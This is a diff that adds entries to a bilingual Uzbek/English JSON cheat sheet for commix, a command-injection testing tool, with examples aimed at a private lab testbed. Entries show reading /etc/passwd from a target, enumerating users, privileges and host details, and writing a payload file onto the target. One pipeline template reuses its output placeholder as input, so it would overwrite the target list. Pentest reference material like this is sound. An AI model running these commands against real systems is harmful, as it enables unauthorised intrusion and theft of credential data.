@@ -20,7 +20,7 @@
     "install": [
       {
         "method": "apt",
-        "command": "sudo apt install commix"
+        "command": "sudo apt install commix -y"
       },
       {
         "method": "pip",
@@ -38,6 +38,38 @@
       "name": {
         "uz": "Asoslar",
         "en": "Basics"
+      }
+    },
+    {
+      "slug": "target-and-requests",
+      "order": 10,
+      "name": {
+        "uz": "Nishon va HTTP so'rovlar",
+        "en": "Target Specification and Requests"
+      }
+    },
+    {
+      "slug": "detection-and-injection",
+      "order": 20,
+      "name": {
+        "uz": "Aniqlash va in'eksiya parametrlari",
+        "en": "Detection and Injection Options"
+      }
+    },
+    {
+      "slug": "enumeration-and-files",
+      "order": 30,
+      "name": {
+        "uz": "Ma'lumot yig'ish va fayllar",
+        "en": "Enumeration and File Access"
+      }
+    },
+    {
+      "slug": "commix-pipelines",
+      "order": 40,
+      "name": {
+        "uz": "commix bilan zanjirli ish oqimlari",
+        "en": "commix Pipelines and Chaining"
       }
     }
   ],
@@ -68,6 +100,748 @@
       "author": "outis",
       "created": "2026-12-02",
       "updated": "2026-12-02"
+    },
+    {
+      "id": "01M8YQG8DG3CPDSCWG0F87R2ZJ",
+      "category": "target-and-requests",
+      "title": {
+        "uz": "Fayldagi nishonlar ro'yxatini (-m) ko'p URL bo'yicha tekshirish",
+        "en": "Scan multiple targets from a bulk list file (-m)"
+      },
+      "command": "commix -m {{FILE}} --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Matnli fayldagi bir nechta URL manzilni ketma-ket tekshiradi.",
+          "flags": [
+            {
+              "flag": "-m",
+              "desc": "Bir nechta nishon URL saqlangan fayl."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Avtomatik rejimda ishlaydi."
+            }
+          ],
+          "example": "commix -m urls.txt --batch"
+        },
+        "en": {
+          "summary": "Reads multiple target URLs from a file and assesses each one automatically.",
+          "flags": [
+            {
+              "flag": "-m",
+              "desc": "Bulk file of target URLs."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Non-interactive execution."
+            }
+          ],
+          "example": "commix -m urls.txt --batch"
+        }
+      },
+      "targets": [
+        "file"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQG8DGRD1TNZTRNEWHB0KH",
+      "category": "target-and-requests",
+      "title": {
+        "uz": "HTTP so'rov faylidan (-r) nishonni yuklab tekshirish",
+        "en": "Load an HTTP request from a file (-r) and test it"
+      },
+      "command": "commix -r {{FILE}} --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Saqlangan xom HTTP so'rov faylini o'qib, undagi parametrlarni tekshiradi.",
+          "flags": [
+            {
+              "flag": "-r",
+              "desc": "HTTP so'rov fayli yo'li."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Interaktiv so'rovlarni o'tkazib yuboradi."
+            }
+          ],
+          "example": "commix -r request.txt --batch"
+        },
+        "en": {
+          "summary": "Parses a saved raw HTTP request file and tests parameters for command injection.",
+          "flags": [
+            {
+              "flag": "-r",
+              "desc": "Path to HTTP request file."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Uses default behavior without prompting."
+            }
+          ],
+          "example": "commix -r request.txt --batch"
+        }
+      },
+      "targets": [
+        "file"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQG8DHBDT7KZ1ZD4DSXH9S",
+      "category": "enumeration-and-files",
+      "title": {
+        "uz": "Nishon tizimdagi faylni (--file-read) o'qish",
+        "en": "Read a file from the target host with --file-read"
+      },
+      "command": "commix --url=\"{{URL}}\" --file-read=\"{{FILE}}\" --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Ko'rsatilgan fayl yo'lidagi ma'lumotni nishon tizimdan o'qiydi.",
+          "flags": [
+            {
+              "flag": "--file-read",
+              "desc": "O'qiladigan faylning to'liq yo'li."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Avtomatik rejim."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" --file-read=\"/etc/passwd\" --batch"
+        },
+        "en": {
+          "summary": "Reads the contents of a specified file path from the target host.",
+          "flags": [
+            {
+              "flag": "--file-read",
+              "desc": "Target file path to read."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Non-interactive mode."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" --file-read=\"/etc/passwd\" --batch"
+        }
+      },
+      "targets": [
+        "url",
+        "file"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQG8DHH4RW6HQXKMRCGP6Y",
+      "category": "enumeration-and-files",
+      "title": {
+        "uz": "Joriy foydalanuvchi, hostname va tizim ma'lumotlarini olish",
+        "en": "Enumerate current user, hostname, and system info"
+      },
+      "command": "commix --url=\"{{URL}}\" --current-user --hostname --sys-info --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Aniqlangan in'eksiya nuqtasi orqali foydalanuvchi nomi, xost nomi va OT ma'lumotlarini oladi.",
+          "flags": [
+            {
+              "flag": "--current-user",
+              "desc": "Joriy foydalanuvchi nomini oladi."
+            },
+            {
+              "flag": "--hostname",
+              "desc": "Xost nomini oladi."
+            },
+            {
+              "flag": "--sys-info",
+              "desc": "Tizim ma'lumotlarini chiqaradi."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" --current-user --hostname --sys-info --batch"
+        },
+        "en": {
+          "summary": "Retrieves current user, hostname, and operating system details via injection.",
+          "flags": [
+            {
+              "flag": "--current-user",
+              "desc": "Retrieves current user."
+            },
+            {
+              "flag": "--hostname",
+              "desc": "Retrieves hostname."
+            },
+            {
+              "flag": "--sys-info",
+              "desc": "Retrieves system information."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" --current-user --hostname --sys-info --batch"
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQG8DHR2ME2VK6RP440ENC",
+      "category": "detection-and-injection",
+      "title": {
+        "uz": "Yuqori tekshiruv darajasi (--level=3) va batafsil chiqish (-v 2)",
+        "en": "Run with detection level 3 and verbosity level 2"
+      },
+      "command": "commix --url=\"{{URL}}\" --level=3 -v 2 --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Eng yuqori tekshiruv darajasida (level 3) kengaytirilgan testlarni bajaradi.",
+          "flags": [
+            {
+              "flag": "--level",
+              "desc": "Test darajasi (1-3)."
+            },
+            {
+              "flag": "-v",
+              "desc": "Batafsillik darajasi (0-4)."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/commix-testbed/scenarios/referer/referer(classic).php\" --level=3 -v 2 --batch"
+        },
+        "en": {
+          "summary": "Executes thorough detection probes at level 3 with increased verbosity.",
+          "flags": [
+            {
+              "flag": "--level",
+              "desc": "Detection test level (1-3)."
+            },
+            {
+              "flag": "-v",
+              "desc": "Verbosity level (0-4)."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/commix-testbed/scenarios/referer/referer(classic).php\" --level=3 -v 2 --batch"
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQG8DJN55P38F62B8ET5ZY",
+      "category": "commix-pipelines",
+      "title": {
+        "uz": "httpx topgan URLlarni commix bulk (-m) rejimiga uzatish",
+        "en": "Pipe httpx live URLs into commix bulk mode (-m)"
+      },
+      "command": "httpx -l {{FILE}} -silent -o {{OUTPUT}} && commix -m {{OUTPUT}} --batch | tee {{OUTPUT}}",
+      "explanation": {
+        "uz": {
+          "summary": "Faol veb-manzillarni faylga yozadi, commix bilan tekshiradi va chiqishni loglaydi.",
+          "flags": [
+            {
+              "flag": "httpx",
+              "desc": "Faol HTTP/HTTPS URLlarni topadi."
+            },
+            {
+              "flag": "-m",
+              "desc": "URLlar faylidan o'qiydi."
+            },
+            {
+              "flag": "tee",
+              "desc": "Chiqishni faylga saqlaydi."
+            }
+          ],
+          "example": "httpx -l domains.txt -silent -o live_urls.txt && commix -m live_urls.txt --batch | tee commix_log.txt"
+        },
+        "en": {
+          "summary": "Probes live URLs with httpx, scans them in bulk mode with commix, and logs output.",
+          "flags": [
+            {
+              "flag": "httpx",
+              "desc": "Discovers live web URLs."
+            },
+            {
+              "flag": "-m",
+              "desc": "Reads bulk target URLs from file."
+            },
+            {
+              "flag": "tee",
+              "desc": "Saves console output to a file."
+            }
+          ],
+          "example": "httpx -l domains.txt -silent -o live_urls.txt && commix -m live_urls.txt --batch | tee commix_log.txt"
+        }
+      },
+      "targets": [
+        "file"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQHYRE5CTMJNVQV7VBFMGR",
+      "category": "target-and-requests",
+      "title": {
+        "uz": "Saytni skanerlash (--crawl) va sahifalarni chiqarish (--crawl-exclude)",
+        "en": "Crawl target URLs (--crawl) and exclude paths (--crawl-exclude)"
+      },
+      "command": "commix --url=\"{{URL}}\" --crawl=2 --crawl-exclude=\"logout\" --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Nishon saytdagi havolalarni ko'rsatilgan chuqurlikda ko'rib chiqadi.",
+          "flags": [
+            {
+              "flag": "--crawl",
+              "desc": "Sayt havolalarini tekshirish chuqurligi."
+            },
+            {
+              "flag": "--crawl-exclude",
+              "desc": "O'tkazib yuboriladigan sahifalar andozasi."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/app/\" --crawl=2 --crawl-exclude=\"logout\" --batch"
+        },
+        "en": {
+          "summary": "Discovers links on a target site up to a specified crawl depth.",
+          "flags": [
+            {
+              "flag": "--crawl",
+              "desc": "Link traversal depth."
+            },
+            {
+              "flag": "--crawl-exclude",
+              "desc": "Pattern for excluded pages."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/app/\" --crawl=2 --crawl-exclude=\"logout\" --batch"
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQHYREBWMT3PTEP4MB4WSY",
+      "category": "enumeration-and-files",
+      "title": {
+        "uz": "Foydalanuvchilar (--users) va huquqlarni (--privileges) tekshirish",
+        "en": "Enumerate system users (--users) and privileges (--privileges)"
+      },
+      "command": "commix --url=\"{{URL}}\" --users --privileges --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Tizim foydalanuvchilari va ularning huquqlari haqidagi ma'lumotlarni so'raydi.",
+          "flags": [
+            {
+              "flag": "--users",
+              "desc": "Tizim foydalanuvchilarini oladi."
+            },
+            {
+              "flag": "--privileges",
+              "desc": "Foydalanuvchi imtiyozlarini tekshiradi."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" --users --privileges --batch"
+        },
+        "en": {
+          "summary": "Queries system account lists and privilege levels through an injection point.",
+          "flags": [
+            {
+              "flag": "--users",
+              "desc": "Retrieves system users."
+            },
+            {
+              "flag": "--privileges",
+              "desc": "Retrieves user privileges."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" --users --privileges --batch"
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQHYREFF0TAYYRK9MBGEZE",
+      "category": "target-and-requests",
+      "title": {
+        "uz": "Sitemap (-x) faylidagi manzillarni tekshirish",
+        "en": "Parse and test target URLs from a sitemap XML file (-x)"
+      },
+      "command": "commix -x {{URL}} --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Masofaviy sitemap.xml faylidagi URL manzillarni o'qib tekshiradi.",
+          "flags": [
+            {
+              "flag": "-x",
+              "desc": "Sitemap XML manzili."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Avtomatik rejim."
+            }
+          ],
+          "example": "commix -x http://192.168.0.23/sitemap.xml --batch"
+        },
+        "en": {
+          "summary": "Reads target endpoints from a remote sitemap.xml file.",
+          "flags": [
+            {
+              "flag": "-x",
+              "desc": "Sitemap URL."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Non-interactive mode."
+            }
+          ],
+          "example": "commix -x http://192.168.0.23/sitemap.xml --batch"
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQM42YE2HEND69ZH9F2M4D",
+      "category": "target-and-requests",
+      "title": {
+        "uz": "Proxy (-l) log faylidan nishonlarni o'qib tekshirish",
+        "en": "Parse targets from an HTTP proxy log file (-l)"
+      },
+      "command": "commix -l {{FILE}} --batch",
+      "explanation": {
+        "uz": {
+          "summary": "HTTP proxy log faylidagi so'rovlardan nishonlarni ajratib tekshiradi.",
+          "flags": [
+            {
+              "flag": "-l",
+              "desc": "HTTP proxy log fayli."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Avtomatik rejim."
+            }
+          ],
+          "example": "commix -l proxy.log --batch"
+        },
+        "en": {
+          "summary": "Extracts and tests candidate targets from a proxy log file.",
+          "flags": [
+            {
+              "flag": "-l",
+              "desc": "Proxy log file."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Batch execution mode."
+            }
+          ],
+          "example": "commix -l proxy.log --batch"
+        }
+      },
+      "targets": [
+        "file"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQM42YF7KPX32GPW9FER4J",
+      "category": "detection-and-injection",
+      "title": {
+        "uz": "Mavjud tamper skriptlar ro'yxatini (--list-tampers) ko'rish",
+        "en": "List available tamper scripts (--list-tampers)"
+      },
+      "command": "commix --list-tampers",
+      "explanation": {
+        "uz": {
+          "summary": "commix tarkibidagi barcha mavjud tamper skriptlar ro'yxatini chiqaradi.",
+          "flags": [
+            {
+              "flag": "--list-tampers",
+              "desc": "Mavjud tamper skriptlarni ko'rsatadi."
+            }
+          ],
+          "example": "commix --list-tampers"
+        },
+        "en": {
+          "summary": "Displays the list of built-in tamper scripts available in commix.",
+          "flags": [
+            {
+              "flag": "--list-tampers",
+              "desc": "Lists tamper scripts."
+            }
+          ],
+          "example": "commix --list-tampers"
+        }
+      },
+      "tags": [
+        "beginner"
+      ],
+      "risk": "passive",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQM42YX775W3N0Q32S3JXE",
+      "category": "target-and-requests",
+      "title": {
+        "uz": "Referer senariysini eng yuqori darajada (--level=3) tekshirish",
+        "en": "Test a referer endpoint at maximum level (--level=3)"
+      },
+      "command": "commix --url=\"{{URL}}\" --level=3 --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Berilgan URL manzilni --level=3 bilan kengaytirilgan rejimda tekshiradi.",
+          "flags": [
+            {
+              "flag": "--url",
+              "desc": "Nishon URL."
+            },
+            {
+              "flag": "--level",
+              "desc": "Test darajasi (1-3)."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/commix-testbed/scenarios/referer/referer(classic).php\" --level=3 --batch"
+        },
+        "en": {
+          "summary": "Tests a target URL at detection level 3 in non-interactive mode.",
+          "flags": [
+            {
+              "flag": "--url",
+              "desc": "Target URL."
+            },
+            {
+              "flag": "--level",
+              "desc": "Detection level (1-3)."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/commix-testbed/scenarios/referer/referer(classic).php\" --level=3 --batch"
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQM42Z0R1Q6VSJ2X1P8JJK",
+      "category": "commix-pipelines",
+      "title": {
+        "uz": "HTTP trafikni (-t) loglab, natijani tee bilan faylga saqlash",
+        "en": "Log HTTP traffic (-t) and save command output with tee"
+      },
+      "command": "commix --url=\"{{URL}}\" -t {{OUTPUT}} --batch | tee {{OUTPUT}}",
+      "explanation": {
+        "uz": {
+          "summary": "HTTP almashinuvni faylga yozadi va terminal chiqishini ham saqlaydi.",
+          "flags": [
+            {
+              "flag": "-t",
+              "desc": "HTTP trafik log fayli."
+            },
+            {
+              "flag": "tee",
+              "desc": "Chiqishni faylga yozadi."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" -t http_traffic.log --batch | tee commix_run.log"
+        },
+        "en": {
+          "summary": "Logs HTTP traffic to a file while saving console output via tee.",
+          "flags": [
+            {
+              "flag": "-t",
+              "desc": "HTTP traffic log file."
+            },
+            {
+              "flag": "tee",
+              "desc": "Writes stdout to file."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" -t http_traffic.log --batch | tee commix_run.log"
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQM42ZRTSFK33DCN3R6E54",
+      "category": "enumeration-and-files",
+      "title": {
+        "uz": "Barcha asosiy tizim ma'lumotlarini (--all) yig'ish",
+        "en": "Retrieve comprehensive host details with --all"
+      },
+      "command": "commix --url=\"{{URL}}\" --all --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Aniqlangan nuqta orqali standart enumeration ma'lumotlarini to'playdi.",
+          "flags": [
+            {
+              "flag": "--all",
+              "desc": "Barcha asosiy ma'lumotlarni oladi."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Avtomatik rejim."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" --all --batch"
+        },
+        "en": {
+          "summary": "Collects standard host enumeration output across available checks.",
+          "flags": [
+            {
+              "flag": "--all",
+              "desc": "Retrieves all enumeration items."
+            },
+            {
+              "flag": "--batch",
+              "desc": "Batch mode."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" --all --batch"
+        }
+      },
+      "targets": [
+        "url"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
+    },
+    {
+      "id": "01M8YQM42ZSJ7NYYSP1Q663H26",
+      "category": "enumeration-and-files",
+      "title": {
+        "uz": "Fayl yozish (--file-write) va manzilini (--file-dest) ko'rsatish",
+        "en": "Write a local file to a target destination (--file-write and --file-dest)"
+      },
+      "command": "commix --url=\"{{URL}}\" --file-write=\"{{FILE}}\" --file-dest=\"{{FILE}}\" --batch",
+      "explanation": {
+        "uz": {
+          "summary": "Lokal faylni nishon tizimdagi ko'rsatilgan manzilga yozadi.",
+          "flags": [
+            {
+              "flag": "--file-write",
+              "desc": "Yoziladigan lokal fayl."
+            },
+            {
+              "flag": "--file-dest",
+              "desc": "Nishondagi saqlash yo'li."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" --file-write=\"payload.txt\" --file-dest=\"/tmp/payload.txt\" --batch"
+        },
+        "en": {
+          "summary": "Writes a local file to a specified path on the target system.",
+          "flags": [
+            {
+              "flag": "--file-write",
+              "desc": "Local source file."
+            },
+            {
+              "flag": "--file-dest",
+              "desc": "Destination path on host."
+            }
+          ],
+          "example": "commix --url=\"http://192.168.0.23/test.php?cmd=1\" --file-write=\"payload.txt\" --file-dest=\"/tmp/payload.txt\" --batch"
+        }
+      },
+      "targets": [
+        "url",
+        "file"
+      ],
+      "tags": [
+        "noisy"
+      ],
+      "risk": "noisy",
+      "author": "local",
+      "created": "2026-12-03",
+      "updated": "2026-12-03"
     }
   ]
 }
